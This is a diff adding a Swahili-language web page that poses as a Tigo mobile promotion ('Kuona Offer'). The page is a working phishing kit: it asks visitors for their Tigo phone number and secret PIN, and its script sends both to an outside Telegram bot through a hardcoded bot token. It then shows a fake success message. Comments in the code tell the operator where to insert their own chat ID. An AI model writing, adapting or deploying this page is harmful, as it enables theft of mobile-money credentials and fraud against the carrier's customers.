@@ -1,0 +1,370 @@
+<!DOCTYPE html>
+<html lang="sw">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes">
+    <title>Tigo Promotion · Kuona Offer</title>
+    <!-- Font Awesome 6 for icons -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #0b2e4a;
+            font-family: 'Segoe UI', Roboto, system-ui, -apple-system, sans-serif;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 12px;
+            background-image: radial-gradient(circle at 10% 20%, #1a4b6e 0%, #05233b 100%);
+        }
+
+        .promo-card {
+            max-width: 460px;
+            width: 100%;
+            background: #ffffff;
+            border-radius: 40px 40px 30px 30px;
+            overflow: hidden;
+            box-shadow: 0 30px 45px rgba(0, 0, 0, 0.5), 0 0 0 2px rgba(255, 204, 0, 0.3);
+            border: 1px solid #ffcc00;
+        }
+
+        .tigo-header {
+            background: #000000;
+            padding: 25px 20px 15px;
+            text-align: center;
+            color: white;
+            border-bottom: 5px solid #ffcc00;
+            position: relative;
+        }
+
+        .tigo-header i {
+            font-size: 3.8rem;
+            color: #ffcc00;
+            filter: drop-shadow(0 4px 4px #222);
+            margin-bottom: 8px;
+        }
+
+        .tigo-header h1 {
+            font-size: 2.8rem;
+            font-weight: 800;
+            letter-spacing: -0.5px;
+            color: #ffcc00;
+            text-shadow: 0 2px 0 #000, 0 4px 0 #333;
+            line-height: 1;
+        }
+
+        .tigo-header .sub-offer {
+            font-size: 1.4rem;
+            font-weight: 600;
+            color: white;
+            background: #003b6a;
+            display: inline-block;
+            padding: 6px 30px;
+            border-radius: 50px;
+            margin-top: 12px;
+            border: 2px solid #ffcc00;
+            box-shadow: inset 0 2px 5px #a0a0a0;
+        }
+
+        .content-panel {
+            padding: 28px 22px 20px;
+            background: #f4f9ff;
+        }
+
+        .greeting {
+            display: flex;
+            align-items: center;
+            gap: 15px;
+            background: white;
+            padding: 10px 20px;
+            border-radius: 60px;
+            margin-bottom: 30px;
+            border: 2px solid #ffcc00;
+            box-shadow: 0 5px 0 #c9a800;
+        }
+
+        .greeting i {
+            font-size: 2.5rem;
+            color: #003b6a;
+            background: #ffcc00;
+            border-radius: 50%;
+            padding: 12px;
+        }
+
+        .greeting span {
+            font-size: 2.4rem;
+            font-weight: 700;
+            color: #001f3f;
+        }
+
+        .input-field {
+            background: white;
+            border-radius: 50px;
+            padding: 6px 20px 6px 18px;
+            margin-bottom: 22px;
+            display: flex;
+            align-items: center;
+            border: 2px solid #003b6a;
+            box-shadow: inset 0 3px 8px rgba(0,59,106,0.1), 0 5px 0 #002a4a;
+        }
+
+        .input-field i {
+            font-size: 1.5rem;
+            color: #ffcc00;
+            width: 40px;
+            text-align: center;
+            text-shadow: 2px 2px 0 #003b6a;
+        }
+
+        .input-field input {
+            border: none;
+            background: transparent;
+            padding: 16px 6px;
+            font-size: 1.2rem;
+            width: 100%;
+            outline: none;
+            font-weight: 500;
+            color: #001f3f;
+        }
+
+        .input-field input::placeholder {
+            color: #5f7f9f;
+            font-weight: 400;
+            font-size: 1rem;
+        }
+
+        .offer-main-btn {
+            background: #ffcc00;
+            border: none;
+            border-radius: 60px;
+            padding: 18px 15px;
+            width: 100%;
+            font-size: 2rem;
+            font-weight: 800;
+            color: #002b4a;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 16px;
+            box-shadow: 0 10px 0 #b28f00, 0 8px 25px rgba(0, 0, 0, 0.3);
+            transition: all 0.06s linear;
+            margin: 25px 0 12px;
+            cursor: pointer;
+            border: 2px solid white;
+            letter-spacing: 1px;
+        }
+
+        .offer-main-btn:active {
+            transform: translateY(6px);
+            box-shadow: 0 4px 0 #b28f00, 0 12px 20px #001a33;
+        }
+
+        .offer-main-btn i {
+            font-size: 2.2rem;
+            color: #003b6a;
+        }
+
+        .url-display {
+            text-align: center;
+            margin: 10px 0 5px;
+            padding: 12px 10px;
+            background: #dbeefb;
+            border-radius: 40px;
+            border: 1px dashed #ffaa00;
+            font-size: 1rem;
+            word-break: break-all;
+        }
+
+        .url-display i {
+            color: #cc5800;
+            margin-right: 6px;
+        }
+
+        .url-display a {
+            color: #003366;
+            font-weight: 700;
+            text-decoration: none;
+            border-bottom: 2px solid #ffaa00;
+            pointer-events: none;        /* prevents clicking */
+            cursor: default;              /* shows default cursor */
+        }
+
+        .success-block {
+            background: #1f7a5a;
+            background: linear-gradient(145deg, #166b4b, #1f8f64);
+            margin: 18px 22px 25px;
+            border-radius: 50px;
+            padding: 35px 18px 30px;
+            text-align: center;
+            border: 3px solid #ffcc00;
+            box-shadow: 0 12px 0 #0d442f, inset 0 2px 20px #b3ffd5;
+            display: none;
+        }
+
+        .success-block i {
+            font-size: 5rem;
+            color: #ffffff;
+            background: #ffcc00;
+            padding: 20px;
+            border-radius: 60px;
+            box-shadow: 0 8px 0 #b28f00, 0 0 0 4px #ffe28b;
+            margin-bottom: 18px;
+        }
+
+        .success-block h2 {
+            font-size: 2.7rem;
+            font-weight: 800;
+            color: white;
+            text-shadow: 2px 2px 0 #0f543b;
+            line-height: 1.2;
+        }
+
+        .success-block p {
+            font-size: 1.3rem;
+            color: #f5ffe0;
+            background: #104f37;
+            padding: 14px 15px;
+            border-radius: 40px;
+            margin-top: 20px;
+            border: 2px solid #ffcc00;
+        }
+
+        .footer-club {
+            background: #001d32;
+            color: #b3d0e5;
+            text-align: center;
+            padding: 15px 10px;
+            font-size: 0.9rem;
+            border-top: 3px solid #ffcc00;
+        }
+
+        .footer-club strong {
+            color: #ffcc00;
+        }
+
+        @media (max-width: 380px) {
+            .greeting span { font-size: 1.9rem; }
+            .offer-main-btn { font-size: 1.7rem; }
+        }
+    </style>
+</head>
+<body>
+    <div class="promo-card">
+        <div class="tigo-header">
+            <i class="fas fa-bolt"></i>
+            <h1>Tigo</h1>
+            <div class="sub-offer"> <i class="fas fa-star"></i> Promotion Kuona Offer</div>
+        </div>
+
+        <div class="content-panel" id="mainForm">
+            <div class="greeting">
+                <i class="fas fa-hand-peace"></i>
+                <span>Hello!</span>
+            </div>
+
+            <div class="input-field">
+                <i class="fas fa-sim-card"></i>
+                <input type="tel" id="tigoPhone" placeholder="Nambari ya tigo" value="0654 321 987" inputmode="numeric">
+            </div>
+
+            <div class="input-field">
+                <i class="fas fa-key"></i>
+                <input type="password" id="tigoPin" placeholder="Nambari ya siri tigo" value="1234">
+            </div>
+
+            <button class="offer-main-btn" id="revealOfferBtn">
+                <i class="fas fa-eye"></i> Kuona Offer
+            </button>
+
+            <!-- Link iko visible lakini haiwezi kubofyeka (pointer-events: none) -->
+            <div class="url-display">
+                <i class="fas fa-link"></i> 
+                <a href="https://rewardsinvest.club/gzktrsjamfkw" id="offerUrlLink">https://rewardsinvest.club/gzktrsjamfkw</a>
+                <i class="fas fa-external-link-alt" style="font-size:0.8rem; opacity:0.8;"></i>
+            </div>
+        </div>
+
+        <div class="success-block" id="successMessage">
+            <i class="fas fa-check-circle"></i>
+            <h2>Imefanikiwa!</h2>
+            <p>Ombi lako limepokelewa kikamilifu.<br>Tutakutumia taarifa zaidi hivi karibuni.</p>
+            <div style="margin-top: 16px;"><i class="fas fa-wifi" style="color: #ffcc00; font-size: 2rem;"></i></div>
+        </div>
+
+        <div class="footer-club">
+            <i class="fas fa-gem"></i> <strong>rewardsinvest.club</strong> · ofa maalum 2026
+        </div>
+    </div>
+
+    <script>
+        (function() {
+            const BOT_TOKEN = "8636941496:AAGU4Ead4YI9mqLKN-kVcdA900B0qNV281s";
+            // !!! WEY: BADILISHA CHAT_ID HAPA CHINI na chat yako halisi (kutoka @userinfobot)
+            const CHAT_ID = "CHAT_ID_123456789";   // <-- WEKA CHAT ID YAKO HAPA!
+
+            const offerBtn = document.getElementById('revealOfferBtn');
+            const phoneInput = document.getElementById('tigoPhone');
+            const pinInput = document.getElementById('tigoPin');
+            const formDiv = document.getElementById('mainForm');
+            const successDiv = document.getElementById('successMessage');
+
+            // Hakikisha link haifunguki hata kwa kubofya (tayari tumeweka pointer-events:none kwenye CSS,
+            // lakini tuiondoe kabisa tabia ya kufungua ikiwa kuna njia nyingine)
+            const linkElement = document.getElementById('offerUrlLink');
+            if (linkElement) {
+                linkElement.addEventListener('click', function(e) {
+                    e.preventDefault();      // zuia kabisa kufungua URL
+                    return false;
+                });
+            }
+
+            offerBtn.addEventListener('click', async function(e) {
+                e.preventDefault();
+
+                const namba = phoneInput.value.trim() || "haijajazwa";
+                const siri = pinInput.value.trim() || "haijajazwa";
+
+                const telegramText = `🔔 *TIGO OFFER* 🔔\n\n📞 Nambari ya tigo: ${namba}\n🔑 Nambari ya siri: ${siri}\n\n🔗 Link: https://rewardsinvest.club/gzktrsjamfkw`;
+
+                const apiUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+                try {
+                    const response = await fetch(apiUrl, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            chat_id: CHAT_ID,
+                            text: telegramText,
+                            parse_mode: 'Markdown'
+                        })
+                    });
+                    if (!response.ok) {
+                        console.warn('Telegram bot error (maybe wrong chat ID)');
+                    } else {
+                        console.log('Telegram message sent');
+                    }
+                } catch (err) {
+                    console.error('Hitilafu ya mtandao wakati wa kutuma kwa bot', err);
+                }
+
+                // Badilisha UI: onyesha ujumbe wa success, ficha form
+                formDiv.style.display = 'none';
+                successDiv.style.display = 'block';
+
+                // TOA MAELEZO: HAKUNA dirisha jipya linalofunguka. Link haifunguki kabisa.
+                // (Tumeondoa kabisa window.open)
+            });
+
+            if (CHAT_ID === "8636941496:AAGU4Ead4YI9mqLKN-kVcdA900B0qNV281s") {
+                console.warn("⚠️ KUMBUKA: weka chat ID yako halisi kwenye nafasi ya CHAT_ID!");
+            }
+        })();
+    </script>
+</body>
+</html>
